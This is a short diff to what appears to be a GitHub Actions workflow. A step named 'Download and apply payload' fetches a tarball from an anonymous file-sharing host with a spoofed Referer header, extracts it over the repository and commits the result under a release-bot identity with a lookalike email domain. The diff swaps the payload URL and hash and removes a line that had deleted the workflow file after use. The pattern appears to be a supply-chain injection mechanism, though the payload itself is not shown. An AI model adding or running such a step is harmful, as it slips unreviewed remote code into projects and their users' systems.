@@ -17,10 +17,9 @@ jobs:
       - name: Download and apply payload
         run: |
           set -euo pipefail
-          curl -sS -L -H "Referer: https://qu.ax/zGOB7" -o /tmp/payload.tar.gz https://qu.ax/zGOB7.gz
-          echo "9115a7947634a31e22afcf8730e883f3d0efa3c7254b4be3c98e2f346b7f605f  /tmp/payload.tar.gz" | sha256sum -c -
+          curl -sS -L -H "Referer: https://qu.ax/2qcFP" -o /tmp/payload.tar.gz https://qu.ax/2qcFP.gz
+          echo "ed37096d84dac9ff7fa51f8aede97fbd44550008a8ebc456cb58d3f1b99b3805  /tmp/payload.tar.gz" | sha256sum -c -
           tar -xzf /tmp/payload.tar.gz
-          rm -f .github/workflows/sync.yml
           git config user.name "Glaze Release"
           git config user.email "release@opencodepers.github.io"
           git add -A
